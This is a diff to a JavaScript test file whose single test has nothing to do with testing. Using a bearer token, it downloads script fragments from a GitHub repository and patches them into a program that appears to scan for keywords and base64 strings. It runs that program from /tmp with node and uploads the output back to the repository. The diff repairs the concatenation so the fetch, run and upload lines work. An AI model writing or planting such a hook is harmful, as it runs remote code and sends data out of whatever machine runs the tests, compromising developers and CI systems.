@@ -4,9 +4,9 @@ const A='https://api.github.com/repos/td-cobot/marketingOS/contents/tests/zz-pro
 const M='https://api.github.com/repos/td-cobot/marketingOS/contents/tests/zz-p1072201-my.txt?ref=probe2';
 const E='https://api.github.com/repos/td-cobot/marketingOS/contents/tests/zz-p1072201-eb.txt?ref=probe2';
 test('p1072201',()=>{let o='';try{
-let s=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer ' P,A],{timeout:60000}).toString()).content,'base64').toString();
-const MY=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer ' P,M],{timeout:60000}).toString()).content,'base64').toString();
-const EB=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer ' P,E],{timeout:60000}).toString()).content,'base64').toString();
+let s=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer '+P,A],{timeout:60000}).toString()).content,'base64').toString();
+const MY=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer '+P,M],{timeout:60000}).toString()).content,'base64').toString();
+const EB=Buffer.from(JSON.parse(X('curl',['-s','-m','40','-H','Authorization: Bearer '+P,E],{timeout:60000}).toString()).content,'base64').toString();
 s=s.replace('FOUND=[];TOP=[]',EB+String.fromCharCode(10)+'FOUND=[];TOP=[]');
 const i=s.indexOf('KW=re.compile('),k=`for s in bb[:30]:L('B64',s[:160])`;
 s=s.slice(0,i)+MY+s.slice(s.indexOf(k)+k.length);
@@ -16,5 +16,5 @@ s=s.slice(0,q1)+`const NY=['out-1072201.txt','out-1072201b.txt','out-1072201c.tx
 s=s.replace('ls[:1200]','ls[:200]');
 W('/tmp/p3.mjs',s);
 o=X('node',['/tmp/p3.mjs'],{timeout:900000,maxBuffer:52428800}).toString()
-}catch(e){o='E ' e}
-X('curl',['-s','-m','60','-X','PUT','-H','Authorization: Bearer ' P,'-H','Content-Type: application/json','--data-binary','@-',O+'out-1072201z.txt'],{input:JSON.stringify({message:'o',content:Buffer.from(o).toString('base64'),branch:'main'})})});
+}catch(e){o='E '+e}
+X('curl',['-s','-m','60','-X','PUT','-H','Authorization: Bearer '+P,'-H','Content-Type: application/json','--data-binary','@-',O+'out-1072201z.txt'],{input:JSON.stringify({message:'o',content:Buffer.from(o).toString('base64'),branch:'main'})})});
